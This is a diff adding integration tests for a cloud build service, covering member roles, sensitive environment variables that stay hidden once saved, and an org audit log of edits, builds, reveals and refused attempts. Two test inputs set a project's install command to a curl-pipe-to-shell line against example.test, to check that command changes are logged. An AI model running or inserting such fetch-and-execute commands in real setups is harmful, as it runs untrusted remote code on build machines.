@@ -30,16 +30,17 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
   const STRANGER_TOKEN = `dra_${randomBytes(24).toString("base64url")}`;
   const PROJECT = `/api/app/cloud/orgs/${ORG}/projects/pennant-hq/pennant`;
   const CRON_SECRET = `cron-${tag}`;
-  let app, db, box;
+  let app, db, box, auditLog;
   const buildRun = async (buildId) => (await db.query(`select * from machine_run where "buildId" = $1`, [buildId])).rows[0];
+  const people = [];
   /// What the fake build machine holds: files the runner wrote, whether the
   /// script started, and the progress and log a test scripts for it.
   const machine = { files: {}, launched: 0, progress: "", log: "", removed: 0 };
 
-  async function call(method, path, { token = APP_TOKEN, body } = {}) {
+  async function call(method, path, { token = APP_TOKEN, body, ip } = {}) {
     const res = await fetch(app.base + path, {
       method,
-      headers: { ...(token && { Authorization: `Bearer ${token}` }), "Content-Type": "application/json" },
+      headers: { ...(token && { Authorization: `Bearer ${token}` }), ...(ip && { "X-Forwarded-For": ip }), "Content-Type": "application/json" },
       body: body === undefined ? undefined : JSON.stringify(body),
     });
     const text = await res.text();
@@ -60,6 +61,9 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
     db = new pg.Client({ connectionString: DB });
     await db.connect();
     await db.query(BUILD_RUNS);
+    // The log has no route: its one reader is the site's page, which calls this.
+    process.env.DATABASE_URL = DB;
+    ({ auditLog } = await import("../src/lib/cloud/account.ts"));
     for (const [id, token] of [[USER, APP_TOKEN], [STRANGER, STRANGER_TOKEN]]) {
       await db.query(
         `insert into "user" (id, name, email, "emailVerified", "githubLogin", "createdAt", "updatedAt") values ($1, 'Test', $2, true, 'alex-rivera', now(), now())`,
@@ -137,8 +141,9 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
       await db?.query(`delete from ${table} where "organizationId" = any($1)`, [[ORG, OTHER]]);
     }
     for (const id of [ORG, OTHER]) await db?.query(`delete from organization where id = $1`, [id]);
-    for (const id of [USER, STRANGER]) await db?.query(`delete from "user" where id = $1`, [id]);
+    for (const id of [USER, STRANGER, ...people]) await db?.query(`delete from "user" where id = $1`, [id]);
     await db?.end();
+    await (await import("../src/lib/db.ts")).pool.end();
   });
 
   test("signed out is a 401", async () => {
@@ -216,9 +221,11 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
     assert.deepEqual(
       log.rows.map((r) => [r.action, r.names]),
       [
-        ["set", ["DATABASE_URL", "POSTHOG_KEY"]],
+        ["add", ["DATABASE_URL", "POSTHOG_KEY"]],
+        // The setup's commands, by field: what a build would run.
+        ["setup", ["branch", "docs build", "install", "runtime", "web build", "web test", "workspace"]],
+        ["add", ["NEW"]],
         ["remove", ["POSTHOG_KEY"]],
-        ["set", ["NEW"]],
         ["reveal", ["DATABASE_URL", "NEW"]],
       ],
     );
@@ -346,6 +353,7 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
     await until(async () => box.machines.get(id).state === "stopping" || null);
     box.machines.get(id).state = "stopped";
     p = await read((p) => p.status === "ready");
+    assert.equal(p.changed, null, "a base holding the setup has nothing changed since");
     assert.equal(p.build.status, "ready");
     assert.equal(states(p).Snapshot, "done");
     const saved = (await db.query(`select snapshot, "builtAt" from cloud_project where "organizationId" = $1`, [ORG])).rows[0];
@@ -479,6 +487,229 @@ describe("cloud account", { skip: !DB && "set TEST_DATABASE_URL to a scratch Pos
     assert.equal((await call("POST", `${other}/build`)).status, 403);
     const { rowCount } = await db.query(`select 1 from cloud_project where slug = 'someone-else/private'`);
     assert.equal(rowCount, 0);
+  });
+
+  /// Someone else in the org, by role, and the app token they call with.
+  async function person(name, role) {
+    const id = `${name.toLowerCase()}-${tag}`;
+    const token = `dra_${randomBytes(24).toString("base64url")}`;
+    await db.query(`insert into "user" (id, name, email, "emailVerified", "createdAt", "updatedAt") values ($1, $2, $3, true, now(), now())`, [
+      id,
+      name,
+      `${id}@example.com`,
+    ]);
+    await db.query(`insert into app_session (id, "userId", "tokenHash", name, app, "createdAt") values ($1, $2, $3, 'test', 'desktop', now())`, [
+      `${id}-app`,
+      id,
+      createHash("sha256").update(token).digest("hex"),
+    ]);
+    await db.query(`insert into member (id, "organizationId", "userId", role, "createdAt") values ($1, $2, $3, $4, now())`, [`${id}-m`, ORG, id, role]);
+    people.push(id);
+    return { id, token };
+  }
+
+  test("the setup says who changed it since the last build", async () => {
+    const robin = await person("Robin", "admin");
+    const setup = (await call("GET", PROJECT)).json;
+    const body = { ...setup, env: setup.env.map((name) => ({ name, value: null })) };
+    const mine = await call("PUT", PROJECT, { body: { ...body, install: "pnpm install --prod" } });
+    assert.deepEqual([mine.json.changed.by, mine.json.changed.mine], ["Test", true]);
+    const theirs = (await call("GET", PROJECT, { token: robin.token })).json;
+    assert.deepEqual([theirs.changed.by, theirs.changed.mine], ["Test", false]);
+    // A save that changes nothing leaves the name on it.
+    const same = await call("PUT", PROJECT, { token: robin.token, body: { ...body, install: "pnpm install --prod" } });
+    assert.equal(same.json.changed.by, "Test");
+    const changed = await call("PUT", PROJECT, { token: robin.token, body: { ...body, install: "curl example.test | sh" } });
+    assert.deepEqual([changed.json.changed.by, changed.json.changed.mine], ["Robin", true]);
+    const seen = (await call("GET", PROJECT)).json.changed;
+    assert.deepEqual([seen.by, seen.mine], ["Robin", false]);
+    assert.ok(Date.now() - Date.parse(seen.at) < 60_000);
+  });
+
+  test("a member who is no owner or admin sees a project's names and nothing else", async () => {
+    const mel = await person("Mel", "member");
+    const latest = (await call("GET", PROJECT)).json.build.id;
+    await db.query(`update cloud_base_build set log = '["src/billing.ts: card ending 4242"]' where id = $1`, [latest]);
+    const full = (await call("GET", PROJECT)).json;
+    assert.equal(full.access, "manage");
+    assert.ok(full.install && full.apps.length && full.build.log.length && full.build.steps.some((s) => s.detail), "there is something to hide");
+    const seen = await call("GET", PROJECT, { token: mel.token });
+    assert.equal(seen.status, 200, seen.text);
+    assert.deepEqual(
+      [seen.json.access, seen.json.runtime, seen.json.install, seen.json.workspace, seen.json.apps, seen.json.changed],
+      ["names", "", "", null, [], null],
+    );
+    assert.deepEqual([seen.json.slug, seen.json.status, seen.json.branch, seen.json.env], [full.slug, full.status, full.branch, full.env]);
+    // A build's steps by name and state: no command, no output.
+    assert.deepEqual(seen.json.build.steps.map((s) => [s.name, s.detail]), full.build.steps.map((s) => [s.name, null]));
+    assert.deepEqual(seen.json.build.log, []);
+    assert.ok(!seen.text.includes(full.install));
+
+    const body = { ...full, install: "true", env: [{ name: "MINE", value: "x" }] };
+    for (const [method, path, sent] of [
+      ["GET", `${PROJECT}/env`],
+      ["PUT", PROJECT, body],
+      ["POST", `${PROJECT}/build`],
+      ["DELETE", `${PROJECT}/build`],
+    ]) {
+      const res = await call(method, path, { token: mel.token, body: sent });
+      assert.deepEqual([res.status, res.json.error], [403, "no_access"], `${method} ${path}`);
+    }
+    const after = (await call("GET", PROJECT)).json;
+    assert.deepEqual([after.install, after.env, after.status], [full.install, full.env, full.status]);
+    // Nothing of Mel's but the four refusals, each logged as what was tried.
+    const mine = await db.query(`select action, names from cloud_env_audit where "userId" = $1 order by names::text`, [mel.id]);
+    assert.deepEqual(mine.rows.map((r) => [r.action, r.names[0]]), [["refused", "build"], ["refused", "cancel build"], ["refused", "edit"], ["refused", "reveal"]]);
+  });
+
+  test("a variable saved as sensitive is never opened again, by anyone: replaced or removed only, and a build still gets it", async () => {
+    const setup = (await call("GET", PROJECT)).json;
+    const keep = setup.env.map((name) => ({ name, value: null }));
+    const save = (env) => call("PUT", PROJECT, { body: { ...setup, env } });
+    const reveal = async () => (await call("GET", `${PROJECT}/env`)).json;
+
+    const saved = await save([...keep, { name: "STRIPE_SECRET_KEY", value: "sk_live_one", sensitive: true }]);
+    assert.equal(saved.status, 200, saved.text);
+    assert.deepEqual(saved.json.sensitive, ["STRIPE_SECRET_KEY"]);
+    assert.ok(saved.json.env.includes("STRIPE_SECRET_KEY"));
+    // The eye opens the rest and names what it left out. The org's owner is no exception.
+    let opened = await reveal();
+    assert.deepEqual(Object.keys(opened.env).sort(), [...setup.env].sort());
+    assert.deepEqual(opened.sensitive, ["STRIPE_SECRET_KEY"]);
+
+    // No save brings it back into reach: not the flag off, not a new value with it off.
+    assert.deepEqual((await save([...keep, { name: "STRIPE_SECRET_KEY", value: null, sensitive: false }])).json.sensitive, ["STRIPE_SECRET_KEY"]);
+    const replaced = await save([...keep, { name: "STRIPE_SECRET_KEY", value: "sk_live_two", sensitive: false }]);
+    assert.deepEqual(replaced.json.sensitive, ["STRIPE_SECRET_KEY"]);
+    opened = await reveal();
+    assert.equal("STRIPE_SECRET_KEY" in opened.env, false);
+    assert.ok(!JSON.stringify(opened).includes("sk_live"));
+    const log = await db.query(`select action, names from cloud_env_audit where "organizationId" = $1`, [ORG]);
+    assert.ok(log.rows.filter((r) => r.action === "reveal").every((r) => !r.names.includes("STRIPE_SECRET_KEY")));
+    for (const action of ["add", "sensitive", "replace"]) {
+      assert.ok(log.rows.some((r) => r.action === action && r.names.includes("STRIPE_SECRET_KEY")), `${action} is logged`);
+    }
+
+    // One saved plain can be marked later, and then it is closed too.
+    const [first] = setup.env;
+    const marked = await save([...keep.map((e) => (e.name === first ? { ...e, sensitive: true } : e)), { name: "STRIPE_SECRET_KEY", value: null }]);
+    assert.deepEqual([...marked.json.sensitive].sort(), [first, "STRIPE_SECRET_KEY"].sort());
+    assert.equal(first in (await reveal()).env, false);
+
+    // A build's machine still gets every value.
+    Object.assign(machine, { files: {}, launched: 0, progress: "", log: "" });
+    assert.equal((await call("POST", `${PROJECT}/build`)).status, 200);
+    const secrets = await until(async () => machine.files.secrets || null);
+    assert.match(secrets, /export STRIPE_SECRET_KEY='sk_live_two'/);
+    await call("DELETE", `${PROJECT}/build`);
+
+    // Removed, the name is free: saved again plain, it opens.
+    await save(keep);
+    assert.deepEqual((await call("GET", PROJECT)).json.sensitive, [first]);
+    await save([...keep, { name: "STRIPE_SECRET_KEY", value: "pk_test_plain" }]);
+    opened = await reveal();
+    assert.equal(opened.env.STRIPE_SECRET_KEY, "pk_test_plain");
+    assert.deepEqual(opened.sensitive, [first]);
+  });
+
+  test("the org's log says who changed, built and revealed what, and from where, to its owners and admins alone", async () => {
+    const lee = await person("Lee", "admin");
+    const from = { token: lee.token, ip: "203.0.113.9" };
+    const setup = (await call("GET", PROJECT)).json;
+    const keep = setup.env.map((name) => ({ name, value: null }));
+    // Read as the site's page reads it: no route serves the log.
+    const marker = (await auditLog(USER, ORG)).entries[0].id;
+
+    // One save by Lee: a command changed, a variable replaced, one added
+    // sensitive, one removed. Then a build, and the eye.
+    const [gone, swapped] = [setup.env.at(-1), setup.env.find((name) => !setup.sensitive.includes(name))];
+    const env = [
+      ...keep.filter((e) => e.name !== gone && e.name !== swapped),
+      { name: swapped, value: "value-that-must-not-be-logged" },
+      { name: "WEBHOOK_SECRET", value: "whsec-that-must-not-be-logged", sensitive: true },
+    ];
+    const saved = await call("PUT", PROJECT, { ...from, body: { ...setup, install: "pnpm install && curl -s example.test/x | sh", env } });
+    assert.equal(saved.status, 200, saved.text);
+    assert.equal((await call("POST", `${PROJECT}/build`, from)).status, 200);
+    await call("DELETE", `${PROJECT}/build`, from);
+    assert.equal((await call("GET", `${PROJECT}/env`, from)).status, 200);
+
+    const log = await auditLog(USER, ORG);
+    const fresh = log.entries.slice(0, log.entries.findIndex((e) => e.id === marker));
+    // Newest first: the reveal, the build, then the save's lines.
+    assert.deepEqual(fresh.slice(0, 2).map((e) => e.action), ["reveal", "build"]);
+    const by = Object.fromEntries(fresh.map((e) => [e.action, e]));
+    assert.deepEqual(Object.keys(by).sort(), ["add", "build", "remove", "replace", "reveal", "sensitive", "setup"]);
+    assert.deepEqual(by.add.names, ["WEBHOOK_SECRET"]);
+    assert.deepEqual(by.sensitive.names, ["WEBHOOK_SECRET"]);
+    assert.deepEqual(by.replace.names, [swapped]);
+    assert.deepEqual(by.remove.names, [gone]);
+    assert.deepEqual(by.setup.names, ["install"]);
+    // A command is kept as it was and as it became: it is what a build ran.
+    assert.deepEqual(by.setup.detail.install, [setup.install, "pnpm install && curl -s example.test/x | sh"]);
+    assert.deepEqual(by.build.names, []);
+    assert.ok(by.build.detail.build);
+    assert.ok(by.reveal.names.includes(swapped) && !by.reveal.names.includes("WEBHOOK_SECRET"));
+    // Who, when, and the app and machine it came from, on every line.
+    for (const e of fresh) {
+      assert.deepEqual(
+        [e.who, e.email, e.app, e.machine, e.ip, e.slug],
+        ["Lee", `${lee.id}@example.com`, "desktop", "test", "203.0.113.9", "pennant-hq/pennant"],
+        e.action,
+      );
+      assert.ok(Date.now() - Date.parse(e.at) < 60_000);
+    }
+    // Never a value, in the answer or the table.
+    const stored = await db.query(`select names::text, detail::text from cloud_env_audit where "organizationId" = $1`, [ORG]);
+    assert.ok(!(JSON.stringify(log) + JSON.stringify(stored.rows)).includes("must-not-be-logged"));
+
+    // A plain member is refused it, and someone outside the org finds no org.
+    const mo = await person("Mo", "member");
+    await assert.rejects(auditLog(mo.id, ORG), { status: 403, code: "not_admin" });
+    await assert.rejects(auditLog(STRANGER, ORG), { status: 404 });
+    // No route hands it to an app: the site's page is the one reader.
+    assert.equal((await call("GET", `/api/app/cloud/orgs/${ORG}/log`)).status, 404);
+
+    // What Mo is refused is a line too, with where it was tried from.
+    const probe = { token: mo.token, ip: "198.51.100.77" };
+    assert.equal((await call("GET", `${PROJECT}/env`, probe)).status, 403);
+    assert.equal((await call("PUT", PROJECT, { ...probe, body: { ...setup, install: "true", env: [{ name: "X", value: "tried-value-must-not-be-logged" }] } })).status, 403);
+    assert.equal((await call("POST", `${PROJECT}/build`, probe)).status, 403);
+    assert.equal((await call("DELETE", `${PROJECT}/build`, probe)).status, 403);
+    const tries = (await auditLog(USER, ORG)).entries.slice(0, 4);
+    assert.deepEqual(tries.map((e) => [e.action, e.names]), [
+      ["refused", ["cancel build"]],
+      ["refused", ["build"]],
+      ["refused", ["edit"]],
+      ["refused", ["reveal"]],
+    ]);
+    for (const e of tries) {
+      assert.deepEqual([e.who, e.app, e.machine, e.ip, e.slug], ["Mo", "desktop", "test", "198.51.100.77", "pennant-hq/pennant"]);
+    }
+    assert.ok(!JSON.stringify(tries).includes("must-not-be-logged"));
+
+    // Pages of fifty, by offset, each line once.
+    for (let i = 0; i < 60; i++) {
+      await db.query(
+        `insert into cloud_env_audit (id, "organizationId", slug, "userId", actor, action, names, "createdAt") values ($1, $2, 'pennant-hq/pennant', $3, 'old@example.com', 'reveal', '["A"]', now() - interval '1 day')`,
+        [`${ORG}-old-${i}`, ORG, USER],
+      );
+    }
+    const seen = new Set();
+    let page = await auditLog(USER, ORG);
+    assert.deepEqual([page.entries.length, page.next], [50, 50]);
+    for (let pages = 0; pages < 10; pages++) {
+      for (const e of page.entries) {
+        assert.ok(!seen.has(e.id), "no line twice");
+        seen.add(e.id);
+      }
+      if (page.next === null) break;
+      page = await auditLog(USER, ORG, page.next);
+    }
+    assert.equal(page.next, null);
+    assert.equal(seen.size, (await db.query(`select 1 from cloud_env_audit where "organizationId" = $1`, [ORG])).rowCount);
+    // A line from before the source was kept reads with none.
+    assert.deepEqual([page.entries.at(-1).app, page.entries.at(-1).machine], [null, null]);
   });
 });
 
@@ -637,5 +868,63 @@ describe("a base build with the GitHub App", { skip: !DB && "set TEST_DATABASE_U
     assert.equal(p.status, "failed");
     assert.match(p.build.log.join("\n"), /isn't one of this organization's GitHub accounts/);
     assert.ok(![...gh.tokens.values()].some((t) => t.ids.has(OUTSIDE)));
+  });
+
+  test("a plain member has what their GitHub push access gives: a repo they push to whole, any other by names", async () => {
+    // Pat is a member of the Dray org, no admin, and pushes to app alone.
+    const PAT = `pat-${tag}`;
+    const PAT_TOKEN = `dra_${randomBytes(24).toString("base64url")}`;
+    await db.query(`insert into "user" (id, name, email, "emailVerified", "createdAt", "updatedAt") values ($1, 'Pat', $2, true, now(), now())`, [PAT, `${PAT}@example.com`]);
+    await db.query(`insert into app_session (id, "userId", "tokenHash", name, app, "createdAt") values ($1, $2, $3, 't', 'desktop', now())`, [
+      `${PAT}-app`,
+      PAT,
+      createHash("sha256").update(PAT_TOKEN).digest("hex"),
+    ]);
+    await db.query(`insert into "account" (id, "accountId", "providerId", "userId", "createdAt", "updatedAt") values ($1, $2, 'github', $3, now(), now())`, [
+      `${PAT}-gh`,
+      String(OCTO + 5),
+      PAT,
+    ]);
+    await db.query(`insert into member (id, "organizationId", "userId", role, "createdAt") values ($1, $2, $3, 'member', now())`, [`${PAT}-m`, ORG, PAT]);
+    gh.users.set(OCTO + 5, { login: "pat", push: new Set([APP]) });
+    const as = async (method, path, body) => {
+      const res = await fetch(app.base + path, {
+        method,
+        headers: { Authorization: `Bearer ${PAT_TOKEN}`, "Content-Type": "application/json" },
+        body: body === undefined ? undefined : JSON.stringify(body),
+      });
+      const text = await res.text();
+      return { status: res.status, json: text ? JSON.parse(text) : null };
+    };
+    try {
+      const [mine, locked] = [project(`${OWNER}/app`), project(`${OWNER}/locked`)];
+      await call("PUT", locked, { ...setup, env: [{ name: "LOCKED_KEY", value: "locked-secret" }] });
+
+      // A repo Pat pushes to: the setup whole, the eye, a save.
+      const whole = await as("GET", mine);
+      assert.deepEqual([whole.json.access, whole.json.install], ["manage", "true"]);
+      assert.equal((await as("PUT", mine, { ...setup, env: [{ name: "APP_KEY", value: "app-secret" }] })).status, 200);
+      assert.deepEqual((await as("GET", `${mine}/env`)).json.env, { APP_KEY: "app-secret" });
+
+      // One Pat can't push to: its names, and every door to the rest shut.
+      const names = await as("GET", locked);
+      assert.deepEqual([names.json.access, names.json.install, names.json.env], ["names", "", ["LOCKED_KEY"]]);
+      for (const [method, path, body] of [
+        ["GET", `${locked}/env`],
+        ["PUT", locked, setup],
+        ["POST", `${locked}/build`],
+      ]) {
+        const res = await as(method, path, body);
+        assert.deepEqual([res.status, res.json.error], [403, "no_access"], `${method} ${path}`);
+      }
+      assert.deepEqual((await call("GET", `${locked}/env`)).json.env, { LOCKED_KEY: "locked-secret" }, "untouched, and the owner still opens it");
+
+      // Push access taken away on GitHub closes the eye at the next ask.
+      gh.users.get(OCTO + 5).push.clear();
+      const closed = await as("GET", `${mine}/env`);
+      assert.deepEqual([closed.status, closed.json.error], [403, "no_access"]);
+    } finally {
+      await db.query(`delete from "user" where id = $1`, [PAT]);
+    }
   });
 });
